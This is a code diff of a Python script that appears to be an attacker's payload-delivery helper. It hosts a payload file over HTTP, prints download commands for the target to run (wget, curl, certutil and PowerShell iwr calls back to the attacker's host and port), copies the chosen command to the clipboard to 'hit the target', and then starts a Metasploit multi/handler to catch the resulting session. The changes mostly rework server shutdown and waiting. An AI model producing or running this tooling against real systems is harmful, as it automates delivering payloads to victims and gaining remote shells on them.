@@ -7,6 +7,8 @@ import socket
 import sys
 import os
 import tempfile
+import select
+import time
 
 # ---------- Helpers ----------
 def is_valid_port(p):
@@ -159,19 +161,13 @@ if server_type != "":
 # ---------- Download commands ----------
 print("on target try:")
 if os_env == 0:
-    # Linux target
     download_cmd = f"wget http://{lhost}:{lport}/{outfile}"
     curl_cmd     = f"curl http://{lhost}:{lport}/{outfile} -o {outfile}"
     py_cmd       = f"python3 -c \"import urllib.request; urllib.request.urlretrieve('http://{lhost}:{lport}/{outfile}','{outfile}')\""
 else:
-    # Windows target
-    download_cmd = (
-        f"certutil -urlcache -split -f http://{lhost}:{lport}/{outfile} {outfile}"
-    )
+    download_cmd = f"certutil -urlcache -split -f http://{lhost}:{lport}/{outfile} {outfile}"
     curl_cmd     = f"curl.exe -o {outfile} http://{lhost}:{lport}/{outfile}"
-    py_cmd       = (
-        f"powershell -c \"iwr http://{lhost}:{lport}/{outfile} -OutFile {outfile}\""
-    )
+    py_cmd       = f"powershell -c \"iwr http://{lhost}:{lport}/{outfile} -OutFile {outfile}\""
 
 print(f"1. {download_cmd}")
 print(f"2. {curl_cmd}")
@@ -182,20 +178,21 @@ get_hit        = threading.Event()
 shutdown_event = threading.Event()
 server_ready   = threading.Event()
 server_error   = {"msg": None}
+httpd_ref      = {"obj": None}    # <-- shared handle for stop_server()
 
 class Handler(http.server.SimpleHTTPRequestHandler):
     def do_GET(self):
         get_hit.set()
         super().do_GET()
     def log_message(self, fmt, *args):
-        pass  # silence
+        pass
 
 def start_server():
-    httpd = None
     try:
         socketserver.TCPServer.allow_reuse_address = True
         httpd = socketserver.TCPServer(("0.0.0.0", lport), Handler)
-        httpd.timeout = 0.5
+        httpd.timeout = 0.25
+        httpd_ref["obj"] = httpd
         server_ready.set()
         while not shutdown_event.is_set():
             httpd.handle_request()
@@ -203,9 +200,9 @@ def start_server():
         server_error["msg"] = str(e)
         server_ready.set()
     finally:
-        if httpd is not None:
+        if httpd_ref["obj"] is not None:
             try:
-                httpd.server_close()
+                httpd_ref["obj"].server_close()
             except Exception:
                 pass
 
@@ -223,14 +220,20 @@ if not server_thread.is_alive():
 print(f"[*] Python HTTP server started on 0.0.0.0:{lport}")
 
 def stop_server():
-    """Signal + join the HTTP server thread so the port is fully released."""
+    # 1. Signal the loop to exit
     shutdown_event.set()
+    # 2. Explicitly close the listening socket — this is what frees the port
+    if httpd_ref["obj"] is not None:
+        try:
+            httpd_ref["obj"].server_close()
+        except Exception:
+            pass
+    # 3. Join the thread (it will exit promptly now)
     server_thread.join(timeout=3)
-    # Give the OS a beat to fully release the socket
-    for _ in range(20):
+    # 4. Confirm port is free
+    for _ in range(30):
         if not port_in_use(lport):
             return True
-        import time
         time.sleep(0.1)
     return False
 
@@ -267,30 +270,30 @@ while chosen_cmd is None:
 copy_to_clipboard(chosen_cmd)
 print("chosen, now hit the target...")
 
-# ---------- Wait for download, then confirm before stopping server ----------
-print("[*] Waiting for GET request from target...")
+# ---------- Wait: GET OR Enter (whichever first). NO second Enter. ----------
+print("[*] Waiting for GET request from target... (or press Enter to start msfconsole now)")
 try:
-    while not get_hit.wait(timeout=0.5):
-        pass
+    while True:
+        if get_hit.wait(timeout=0.25):
+            print("[*] GET request detected. Proceeding to msfconsole.")
+            break
+        if sys.stdin in select.select([sys.stdin], [], [], 0)[0]:
+            sys.stdin.readline()
+            print("[*] Enter pressed. Proceeding to msfconsole.")
+            break
 except KeyboardInterrupt:
     stop_server()
     print("\n[*] Interrupted. Exiting.")
     sys.exit(0)
 
-print("GET req hit. Ensure the download on the target is complete, then press enter to stop the server and start msfconsole...")
-try:
-    input()
-except EOFError:
-    pass
-
-# Tear down HTTP server BEFORE msfconsole binds to the same port
+# ---------- Tear down HTTP server BEFORE msfconsole binds ----------
 print(f"[*] Stopping HTTP server on port {lport}...")
 if stop_server():
     print(f"[*] Port {lport} released.")
 else:
     print(f"[!] Port {lport} still appears in use; msfconsole may fail to bind.")
 
-# ---------- msfconsole handler (foreground, same shell) ----------
+# ---------- msfconsole handler ----------
 def launch_msfconsole():
     rc_lines = [
         "use exploit/multi/handler",
